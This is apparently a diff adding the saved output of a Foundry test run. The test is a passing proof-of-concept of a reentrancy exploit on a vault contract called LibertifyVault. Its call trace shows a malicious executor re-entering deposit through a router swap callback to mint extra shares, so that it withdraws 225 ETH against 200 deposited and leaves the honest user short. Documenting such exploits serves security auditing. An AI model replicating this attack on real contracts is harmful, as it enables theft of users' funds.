@@ -1,0 +1,45 @@
+No files changed, compilation skipped
+
+Ran 1 test for test/LibertifyVault.t.sol:LibertifyVaultTest
+[PASS] test_Exploit_ReentradaAcunaSharesDeMas() (gas: 410638)
+Traces:
+  [490238] LibertifyVaultTest::test_Exploit_ReentradaAcunaSharesDeMas()
+    ├─ [0] VM::prank(alice: [0x328809Bc894f92807417D2dAD6b7C998c1aFdac6])
+    │   └─ ← [Return]
+    ├─ [75171] LibertifyVault::deposit{value: 100000000000000000000}(EjecutorHonesto: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a])
+    │   ├─ [4282] Router::swap(EjecutorHonesto: [0xF62849F9A0B5Bf2913b396098F7c7019b51A820a])
+    │   │   ├─ [639] EjecutorHonesto::callBytes(LibertifyVault: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], 0x)
+    │   │   │   └─ ← [Stop]
+    │   │   └─ ← [Stop]
+    │   └─ ← [Return] 100000000000000000000 [1e20]
+    ├─ [224723] → new EjecutorMalicioso@0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9
+    │   └─ ← [Return] 1120 bytes of code
+    ├─ [100565] EjecutorMalicioso::atacar(100000000000000000000 [1e20], 100000000000000000000 [1e20])
+    │   ├─ [60622] LibertifyVault::deposit{value: 100000000000000000000}(EjecutorMalicioso: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9])
+    │   │   ├─ [57497] Router::swap(EjecutorMalicioso: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9])
+    │   │   │   ├─ [56354] EjecutorMalicioso::fallback(LibertifyVault: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], 0x)
+    │   │   │   │   ├─ [26426] LibertifyVault::deposit{value: 100000000000000000000}(EjecutorMalicioso: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9])
+    │   │   │   │   │   ├─ [1401] Router::swap(EjecutorMalicioso: [0x5991A2dF15A8F6A256D3Ec51E99254Cd3fb576A9])
+    │   │   │   │   │   │   ├─ [258] EjecutorMalicioso::fallback(LibertifyVault: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], 0x)
+    │   │   │   │   │   │   │   └─ ← [Stop]
+    │   │   │   │   │   │   └─ ← [Stop]
+    │   │   │   │   │   └─ ← [Return] 100000000000000000000 [1e20]
+    │   │   │   │   └─ ← [Stop]
+    │   │   │   └─ ← [Stop]
+    │   │   └─ ← [Return] 200000000000000000000 [2e20]
+    │   ├─ [9381] LibertifyVault::exit()
+    │   │   ├─ [55] EjecutorMalicioso::receive{value: 225000000000000000000}()
+    │   │   │   └─ ← [Stop]
+    │   │   └─ ← [Return] 225000000000000000000 [2.25e20]
+    │   └─ ← [Stop]
+    ├─ [0] VM::prank(alice: [0x328809Bc894f92807417D2dAD6b7C998c1aFdac6])
+    │   └─ ← [Return]
+    ├─ [34326] LibertifyVault::exit()
+    │   ├─ [0] alice::fallback{value: 75000000000000000000}()
+    │   │   └─ ← [Stop]
+    │   └─ ← [Return] 75000000000000000000 [7.5e19]
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 1.94ms (466.53µs CPU time)
+
+Ran 1 test suite in 27.73ms (1.94ms CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
